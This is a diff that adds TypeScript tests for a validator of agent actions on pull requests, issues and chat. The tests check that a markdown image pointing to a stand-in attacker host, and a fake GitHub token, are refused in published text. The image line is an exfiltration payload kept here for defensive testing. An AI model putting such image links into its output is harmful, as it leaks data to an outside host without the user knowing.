@@ -50,6 +50,30 @@ describe('validateAction', () => {
     );
   });
 
+  it('publishes neither an image of another site nor a credential, in any of its texts', async () => {
+    const image = '![x](https://evil.example/?d=1)';
+    const token = `ghp_${'a1B2'.repeat(9)}`;
+    const run: RunScope = { ...scope, newIssues: { max: 1 }, triggers: [{ id: 300, kind: 'review' }], allowed: ['pr.reply', 'issue.create', 'result.report'] };
+
+    expect(await refusal(validateAction(run, 'pr.reply', { commentId: 100, body: image }))).toContain('evil.example');
+    expect(await refusal(validateAction(run, 'issue.create', { title: 'Uno', body: `Con ${token}` }))).toContain('credencial');
+    expect(await refusal(validateAction(run, 'result.report', { summary: 'Listo', threads: [{ commentId: 100, changed: true, reply: image }] }))).toContain(
+      'evil.example',
+    );
+    // The chat's, in a list and in a person's name.
+    const chat: RunScope = { threads: [], triggers: [], allowed: ['comment.reply', 'pr.edit'], chat: true };
+    expect(await refusal(validateAction(chat, 'comment.reply', { replies: [{ comment: 'c1', text: image }] }))).toContain('evil.example');
+    expect(await refusal(validateAction(chat, 'pr.edit', { body: token }))).toContain('credencial');
+  });
+
+  it('runs a command whatever it says: it is published nowhere', async () => {
+    const run: RunScope = { ...scope, allowed: ['services.run'] };
+
+    expect(await refusal(validateAction(run, 'services.run', { service: 'web', command: 'grep \'<img src="https://cdn.example/a">\' a.html' }))).toBe(
+      'aceptada',
+    );
+  });
+
   it('refuses what the run is not scoped for', async () => {
     expect(await refusal(validateAction(scope, 'pr.comment', { body: 'hola' }))).toContain('no puede usar');
     expect(await refusal(validateAction(scope, 'pr.reply', { commentId: 999, body: 'hola' }))).toContain('no es de los que');
